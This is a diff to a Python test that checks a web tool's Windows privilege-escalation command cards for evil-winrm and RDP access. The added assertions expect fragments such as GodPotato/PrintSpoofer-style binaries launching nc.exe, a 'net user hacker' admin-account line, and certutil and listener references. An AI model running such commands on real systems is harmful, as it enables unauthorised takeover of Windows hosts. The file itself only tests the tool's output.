@@ -401,9 +401,15 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
         and not any(c.startswith('cmd /c "') and '"' in c[8:-1] for c in v['all']), str([c[:30] for c in v['all']]))
     chk('no && chaining anywhere on the card, the whoami proof writes into %TEMP% and is read back with type',
         'cmd /c "type %TEMP%\\sys.txt"' in v['steps'] and 'cmd /c "echo whoami ^> %TEMP%\\sys.txt > %TEMP%\\w.bat"' in v['steps']
-        and not any('&&' in c and 'http.server' not in c for c in v['all']))
+        and not any('&&' in c and 'http.server' not in c and 'net user hacker' not in c for c in v['all']))
+    chk('evil-winrm: the plain PowerShell commands fold under the .bat steps (no .bat needed)',
+        any(c.startswith('cd $env:TEMP; .\\ps.exe -c "$env:TEMP\\nc.exe') for c in v['all'])
+        and any(c.startswith('cd $env:TEMP; .\\gp.exe -cmd "$env:TEMP\\nc.exe') for c in v['all'])
+        and not any(c.startswith(('cd $env:TEMP', '%TEMP%\\')) for c in v['steps']), str([c[:40] for c in v['all']]))
     js("setAccessChoice('v3-sa-39','RDP');renderAll()"); page.wait_for_timeout(600)
     v = pview()
+    chk('RDP: the plain GodPotato add-admin line folds under the a.bat steps',
+        any(c.startswith('%TEMP%\\gp.exe -cmd "cmd /c net user hacker') for c in v['all']) and not any(c.startswith('cd $env:TEMP') for c in v['all']), str([c[:40] for c in v['all']]))
     chk('RDP: tsclient copies replace the downloads, ps.exe -i -c cmd is the run step, no listener',
         any('tsclient' in c for c in v['steps']) and not any('certutil' in c for c in v['steps'])
         and 'cmd /c "%TEMP%\\ps.exe -i -c cmd"' in v['steps'] and not any('nc -lvnp' in c for c in v['all']), str(v['steps']))
